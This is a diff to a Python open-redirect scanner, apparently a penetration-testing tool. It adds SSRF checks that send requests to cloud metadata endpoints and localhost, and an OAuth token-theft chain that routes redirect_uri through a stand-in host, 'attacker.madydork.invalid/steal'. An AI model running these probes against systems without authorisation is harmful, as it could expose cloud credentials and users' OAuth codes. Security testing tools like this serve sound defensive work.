@@ -1,5 +1,5 @@
 """
-Open Redirect Scanner v2.0
+Open Redirect Scanner v2.0 — Exploitation Depth Parity
 
 Detects:
 1. Parameter-based redirects (url=, redirect=, next=, etc.)
@@ -10,6 +10,9 @@ Detects:
 6. Data URI redirects
 7. Encoding bypass (double, unicode, IP obfuscation, null byte)
 8. Fragment-based redirects
+9. v2.0: Redirect→SSRF chain (server-side follow detection)
+10. v2.0: OAuth token-theft chain
+11. v2.0: Severity classification
 
 Integrates with: main_v3 pipeline
 """
@@ -33,6 +36,8 @@ class RedirectResult:
     final_url: str = ""           # Where it actually redirects
     confidence: float = 0.0
     severity: str = "medium"
+    ssrf_confirmed: bool = False
+    token_theft: bool = False
 
 
 # Canary domain for redirect detection
@@ -153,6 +158,23 @@ class OpenRedirectScanner:
         # OAuth redirect_uri parameter tests
         oauth_results = await self._test_oauth_redirect(url, session)
         results.extend(oauth_results)
+
+        # ── v2.0 exploitation chains on confirmed redirects ──
+        if results:
+            first_hit = results[0]
+            # Chain 1: Redirect → SSRF
+            ssrf_r = await self.verify_ssrf_via_redirect(url, session, first_hit)
+            if ssrf_r:
+                results.append(ssrf_r)
+            # Chain 2: OAuth token theft
+            token_r = await self.verify_oauth_token_theft(url, session, first_hit)
+            if token_r:
+                results.append(token_r)
+
+        # ── v2.0 severity classification ──
+        for r in results:
+            if not r.severity or r.severity == "medium":
+                r.severity = self.classify_severity(r)
 
         if results:
             logger.info(f"[REDIRECT] Found {len(results)} open redirects on {url[:60]}")
@@ -415,4 +437,188 @@ class OpenRedirectScanner:
                         continue
 
         return results
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: REDIRECT → SSRF CHAIN
+    # ═══════════════════════════════════════════════════════════════
+
+    async def verify_ssrf_via_redirect(
+        self, url: str, session: aiohttp.ClientSession,
+        base_result: 'RedirectResult',
+    ) -> Optional['RedirectResult']:
+        """Check if the server follows the redirect server-side (SSRF).
+
+        When an open redirect exists, if the server itself follows the
+        redirect (not just the browser), it becomes an SSRF vector.
+        Tests by pointing redirect at internal metadata endpoints and
+        checking if the response contains expected cloud metadata.
+        """
+        _SSRF_TARGETS = [
+            ("http://169.254.169.254/latest/meta-data/", "aws", "ami-id|instance-id|security-credentials"),
+            ("http://metadata.google.internal/computeMetadata/v1/", "gcp", "attributes|instance|project"),
+            ("http://169.254.169.254/metadata/v1/", "digitalocean", "droplet_id|hostname|region"),
+            ("http://127.0.0.1:80/", "localhost", ""),
+            ("http://[::1]/", "ipv6_localhost", ""),
+        ]
+
+        parsed = urlparse(url)
+        params = parse_qs(parsed.query, keep_blank_values=True)
+        param = base_result.parameter
+        if param.startswith("["):
+            return None  # Header-based redirects aren't server-side followable
+
+        for ssrf_target, cloud, indicators in _SSRF_TARGETS:
+            async with self._semaphore:
+                try:
+                    if params and param in params:
+                        test_url = self._inject_param_raw(url, param, params, ssrf_target)
+                    else:
+                        continue
+
+                    async with session.get(
+                        test_url, ssl=False,
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        allow_redirects=True,  # Follow redirect to see what server returns
+                    ) as resp:
+                        body = await self._safe_read_body(resp)
+                        # Check if response contains cloud metadata indicators
+                        if indicators:
+                            for indicator in indicators.split("|"):
+                                if indicator in body.lower():
+                                    return RedirectResult(
+                                        url=url, parameter=param,
+                                        vulnerable=True,
+                                        redirect_type="ssrf_via_redirect",
+                                        payload_used=ssrf_target,
+                                        final_url=ssrf_target,
+                                        confidence=0.95,
+                                        severity="critical",
+                                        ssrf_confirmed=True,
+                                    )
+                        else:
+                            # For localhost, check if response differs from 404
+                            if resp.status == 200 and len(body) > 100:
+                                return RedirectResult(
+                                    url=url, parameter=param,
+                                    vulnerable=True,
+                                    redirect_type="ssrf_via_redirect",
+                                    payload_used=ssrf_target,
+                                    final_url=ssrf_target,
+                                    confidence=0.75,
+                                    severity="high",
+                                    ssrf_confirmed=True,
+                                )
+                except Exception as e:
+                    logger.debug(f"[REDIRECT] SSRF chain error: {e}")
+
+        return None
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: OAUTH TOKEN-THEFT CHAIN
+    # ═══════════════════════════════════════════════════════════════
+
+    async def verify_oauth_token_theft(
+        self, url: str, session: aiohttp.ClientSession,
+        base_result: 'RedirectResult',
+    ) -> Optional['RedirectResult']:
+        """Test if open redirect can be used to steal OAuth tokens/codes.
+
+        When an open redirect exists on the same domain as an OAuth
+        callback endpoint, an attacker can chain:
+        1. Set redirect_uri to the open redirect URL
+        2. Open redirect forwards to attacker domain
+        3. Authorization code/token is leaked in the URL fragment
+
+        This test checks if OAuth endpoints accept the open redirect
+        URL as a valid redirect_uri.
+        """
+        parsed = urlparse(url)
+        base = f"{parsed.scheme}://{parsed.netloc}"
+        param = base_result.parameter
+
+        # Construct a URL that uses the open redirect to forward to attacker
+        # The open redirect param gets set to our domain
+        redirect_via_vuln = f"{url.split('?')[0]}?{param}=https://attacker.madydork.invalid/steal"
+
+        oauth_endpoints = [
+            "/oauth/authorize", "/authorize", "/auth",
+            "/oauth2/authorize", "/connect/authorize",
+            "/api/oauth/authorize", "/login/oauth/authorize",
+        ]
+
+        for oauth_path in oauth_endpoints:
+            test_url = (
+                f"{base}{oauth_path}"
+                f"?redirect_uri={quote(redirect_via_vuln, safe='')}"
+                f"&response_type=code"
+                f"&client_id=test"
+                f"&scope=openid"
+            )
+            async with self._semaphore:
+                try:
+                    async with session.get(
+                        test_url, ssl=False,
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        allow_redirects=False,
+                    ) as resp:
+                        if resp.status in (301, 302, 303, 307, 308):
+                            location = resp.headers.get("Location", "")
+                            # Check if OAuth accepted our redirect_uri
+                            # (it would redirect to our open-redirect URL with code= appended)
+                            if "code=" in location or param in location or \
+                               redirect_via_vuln[:50] in location:
+                                return RedirectResult(
+                                    url=test_url, parameter="redirect_uri",
+                                    vulnerable=True,
+                                    redirect_type="oauth_token_theft",
+                                    payload_used=redirect_via_vuln[:120],
+                                    final_url=location[:200],
+                                    confidence=0.90,
+                                    severity="critical",
+                                    token_theft=True,
+                                )
+                        # Also check 200 with login form that has our redirect_uri
+                        elif resp.status == 200:
+                            body = await self._safe_read_body(resp)
+                            if redirect_via_vuln[:40] in body or \
+                               "attacker.madydork.invalid" in body:
+                                return RedirectResult(
+                                    url=test_url, parameter="redirect_uri",
+                                    vulnerable=True,
+                                    redirect_type="oauth_token_theft",
+                                    payload_used=redirect_via_vuln[:120],
+                                    final_url="(login form with redirect_uri accepted)",
+                                    confidence=0.80,
+                                    severity="high",
+                                    token_theft=True,
+                                )
+                except Exception as e:
+                    logger.debug(f"[REDIRECT] OAuth token theft test error: {e}")
+
+        return None
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: SEVERITY CLASSIFICATION
+    # ═══════════════════════════════════════════════════════════════
+
+    @staticmethod
+    def classify_severity(result: 'RedirectResult') -> str:
+        """Classify redirect severity based on exploitation chain."""
+        if result.ssrf_confirmed:
+            return "critical"
+        if result.token_theft:
+            return "critical"
+        rtype = result.redirect_type.lower()
+        if "ssrf" in rtype:
+            return "critical"
+        if "oauth" in rtype:
+            return "high"
+        if "header_redirect" in rtype:
+            return "high"
+        if "javascript" in rtype or "data_uri" in rtype:
+            return "medium"
+        if "meta_redirect" in rtype or "js_redirect" in rtype:
+            return "medium"
+        # Standard open redirect
+        return "medium"
 
